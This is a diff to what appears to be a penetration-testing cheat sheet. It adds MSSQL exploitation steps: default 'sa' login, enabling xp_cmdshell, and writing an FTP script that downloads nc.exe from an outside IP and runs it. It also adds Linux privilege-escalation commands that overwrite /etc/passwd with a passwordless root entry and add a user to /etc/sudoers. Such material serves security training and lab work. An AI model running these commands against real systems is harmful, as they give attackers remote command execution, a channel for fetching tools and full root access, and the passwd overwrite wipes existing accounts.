@@ -245,6 +245,34 @@ nano/vi the file and copy paste in.
 
 `python mssqlclient.py thinc.local/username:password@target -port port`       
 default usernames are sa , root    
+`SELECT name FROM master..sysdatabases`    
+`go`     
+if you see a list of databases, you are system administrator!       
+
+**Configuring Shell**    
+`exec sp_configure ‘show advanced options’, 1`    
+`go`    
+`reconfigure`    
+`go`    
+`exec sp_configure ‘xp_cmdshell’, 1`    
+`go`    
+`reconfigure`    
+`go`    
+`xp_cmdshell 'dir C:\'`    
+`go`    
+
+**Uploading nc.exe to windows environment in mssql shell**    
+
+`xp_cmdshell echo open 10.11.0.169 > ftp.txt`    
+`xp_cmdshell echo USER anonymous >> ftp.txt`    
+`xp_cmdshell echo ftp >> ftp.txt`    
+`xp_cmdshell echo bin >> ftp.txt`    
+`xp_cmdshell echo GET nc.exe >> ftp.txt`    
+`xp_cmdshell echo bye >> ftp.txt`    
+
+**Execute**    
+
+`xp_cmdshell ftp -v -n -s:ftp.txt`     
 
 ### * Password Cracking 
 ***
@@ -289,5 +317,11 @@ Try different default passswords such as the username itself , password , root ,
 **Permissions for files**    
 `ls -lah /etc/passwd`    
 `ls -lah /etc/shadow`    
+
 if user can write into these files , just add root user and password by:   
 `echo root::0:0:root:/root:/bin/bash > /etc/passwd`    
+
+`ls -lah /etc/sudoers`    
+
+if user can write into this file, just add user to sudoer list    
+`username ALL=(ALL) ALL`    
